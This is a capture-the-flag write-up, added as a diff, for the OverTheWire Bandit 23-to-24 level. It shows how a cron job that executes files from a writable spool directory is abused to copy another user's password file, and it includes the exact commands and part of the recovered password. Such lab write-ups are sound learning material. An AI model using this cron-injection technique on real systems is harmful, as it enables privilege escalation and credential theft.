@@ -1,0 +1,173 @@
+----------Bandit 23 -> 24 OverTheWire - Linux Write Up - Wargame----------
+--- Challegue Overview ---
+At this level, we're told there's a cron job that runs automatically at regular intervals. The goal is to exploit this and obtain the password for bandit24.
+
+--- Procedure ---
+The first step was to list the route they gave us as a clue, to visualize the tasks that are scheduled within cron.
+  bandit23@bandit:~$ ls /etc/cron.d
+  behemoth4_cleanup  clean_tmp  cronjob_bandit22  cronjob_bandit23  cronjob_bandit24  e2scrub_all  leviathan5_cleanup  manpage3_resetpw_job  otw-tmp-dir  sysstat
+
+What we're interested in is the cronjob_bandit24 file, so if we want to see it we must...
+  bandit23@bandit:~$ cat /etc/cron.d/cronjob_bandit24
+  @reboot bandit24 /usr/bin/cronjob_bandit24.sh &> /dev/null
+  * * * * * bandit24 /usr/bin/cronjob_bandit24.sh &> /dev/null
+
+We can see that it's running every minute since we see 5 asterisks. Now we see that it gives us a path to a script; let's see what's inside
+  bandit23@bandit:~$ cat /usr/bin/cronjob_bandit24.sh
+  #!/bin/bash
+  shopt -s nullglob
+  myname=$(whoami)
+
+  cd /var/spool/"$myname"/foo || exit 
+  echo "Executing and deleting all scripts in /var/spool/$myname/foo:"
+  for i in * .*;
+  do
+      if [ "$i" != "." ] && [ "$i" != ".." ];
+      then
+          echo "Handling $i"
+          owner="$(stat --format "%U" "./$i")"
+          if [ "${owner}" = "bandit23" ] && [ -f "$i" ]; then
+              timeout -s 9 60 "./$i"
+          fi
+          rm -rf "./$i"
+      fi
+  done
+
+We see the script's structure and where it's redirecting to, and we can read: "Executing and deleting all scripts in /var/spool/$myname/foo:" 
+This matches what we were warned about on the Bandit website. Besides, the $myname variable appears in the path, which we will change to 
+bandit24 so that it will later return the correct password. We will create a directory in the temporary directory.
+  bandit23@bandit:~$ mkdir -p /tmp/bandit24_tmp
+  
+And let's go to that directory.
+  bandit23@bandit:~$ cd /tmp/bandit24_tmp
+  
+Now we're going to give the directory permission to be written to. We'll use the parameter 777 because it grants full permissions to users and 
+owners of other groups.
+  bandit23@bandit:~$ chmod 777 tmp/bandit24_tmp
+
+Now we create a file called "exploit.sh"
+  bandit23@bandit:/tmp/bandit24_tmp$ echo "cat /etc/bandit_pass/bandit24 > /tmp/bandit24_tmp/pswd.txt" > exploit.sh
+
+This will cause it to read the bandit24 file located in the passwords directory each time it runs, redirecting the output to another file we 
+will create called pswd.txt, which is in the directory we created.
+We will create the pswd.txt file, and also give permissions to the pswd.txt and exploit.sh files.
+  bandit23@bandit:/tmp/bandit24_tmp$ touch pswd.txt
+  bandit23@bandit:/tmp/bandit24_tmp$ chmod 777 pswd.txt
+  bandit23@bandit:/tmp/bandit24_tmp$ chmod 777 exploit.sh
+
+Finally, we will copy the exploit.sh file to the folder they gave us /var/spool/$myname/foo/ changing $myname to bandit24, so that we get the correct password
+  bandit23@bandit:/tmp/bandit24_tmp$ cp exploit.sh /var/spool/bandit24/foo/
+
+Now we wait at least a minute and check the pswd.txt file for the password
+  bandit23@bandit:/tmp/bandit24_tmp$ cat pswd.txt
+  gb8-RRC-shu-XI0-UuR-ypO-jiZ-f3G- (I removed some characters so as not to post the entire password)
+
+We tried to log in as bandit24
+    ┌──(root㉿kali)-[~]
+  └─# ssh bandit24@bandit.labs.overthewire.org -p 2220
+                           _                     _ _ _   
+                          | |__   __ _ _ __   __| (_) |_ 
+                          | '_ \ / _` | '_ \ / _` | | __|
+                          | |_) | (_| | | | | (_| | | |_ 
+                          |_.__/ \__,_|_| |_|\__,_|_|\__|
+                                                         
+  
+                        This is an OverTheWire game server. 
+              More information on http://www.overthewire.org/wargames
+  
+  backend: gibson-0
+  bandit24@bandit.labs.overthewire.org's password: 
+  
+        ,----..            ,----,          .---.
+       /   /   \         ,/   .`|         /. ./|
+      /   .     :      ,`   .'  :     .--'.  ' ;
+     .   /   ;.  \   ;    ;     /    /__./ \ : |
+    .   ;   /  ` ; .'___,/    ,' .--'.  '   \' .
+    ;   |  ; \ ; | |    :     | /___/ \ |    ' '
+    |   :  | ; | ' ;    |.';  ; ;   \  \;      :
+    .   |  ' ' ' : `----'  |  |  \   ;  `      |
+    '   ;  \; /  |     '   :  ;   .   \    .\  ;
+     \   \  ',  /      |   |  '    \   \   ' \ |
+      ;   :    /       '   :  |     :   '  |--"
+       \   \ .'        ;   |.'       \   \ ;
+    www. `---` ver     '---' he       '---" ire.org
+
+
+  Welcome to OverTheWire!
+
+  If you find any problems, please report them to the #wargames channel on
+  discord or IRC.
+
+  --[ Playing the games ]--
+
+    This machine might hold several wargames.
+    If you are playing "somegame", then:
+
+      * USERNAMES are somegame0, somegame1, ...
+      * Most LEVELS are stored in /somegame/.
+      * PASSWORDS for each level are stored in /etc/somegame_pass/.
+
+    Write-access to homedirectories is disabled. It is advised to create a
+    working directory with a hard-to-guess name in /tmp/.  You can use the
+    command "mktemp -d" in order to generate a random and hard to guess
+    directory in /tmp/.  Read-access to both /tmp/ is disabled and to /proc
+    restricted so that users cannot snoop on eachother. Files and directories
+    with easily guessable or short names will be periodically deleted! The /tmp
+    directory is regularly wiped.
+    Please play nice:
+
+      * don't leave orphan processes running
+      * don't leave exploit-files laying around
+      * don't annoy other players
+      * don't post passwords or spoilers
+      * again, DONT POST SPOILERS!
+        This includes writeups of your solution on your blog or website!
+
+  --[ Tips ]--
+
+    This machine has a 64bit processor and many security-features enabled
+    by default, although ASLR has been switched off.  The following
+    compiler flags might be interesting:
+
+      -m32                    compile for 32bit
+      -fno-stack-protector    disable ProPolice
+      -Wl,-z,norelro          disable relro
+
+    In addition, the execstack tool can be used to flag the stack as
+    executable on ELF binaries.
+
+    Finally, network-access is limited for most levels by a local
+    firewall.
+
+  --[ Tools ]--
+
+   For your convenience we have installed a few useful tools which you can find
+   in the following locations:
+
+      * gef (https://github.com/hugsy/gef) in /opt/gef/
+      * pwndbg (https://github.com/pwndbg/pwndbg) in /opt/pwndbg/
+      * gdbinit (https://github.com/gdbinit/Gdbinit) in /opt/gdbinit/
+      * pwntools (https://github.com/Gallopsled/pwntools)
+      * radare2 (http://www.radare.org/)
+
+  --[ More information ]--
+
+    For more information regarding individual wargames, visit
+    http://www.overthewire.org/wargames/
+
+    For support, questions or comments, contact us on discord or IRC.
+
+    Enjoy your stay!
+
+  bandit24@bandit:~$ 
+  
+--- Security Impact ---
+On a real server, this would be a critical vulnerability. If the cron job ran as root, an attacker could:
+
+Execute code as root
+Gain full system control
+Install backdoors
+Escalate privileges
+
+--- Personal Reflection ---
+I could see that small insecurities could be exploited to climb the ladder of privilege very easily...
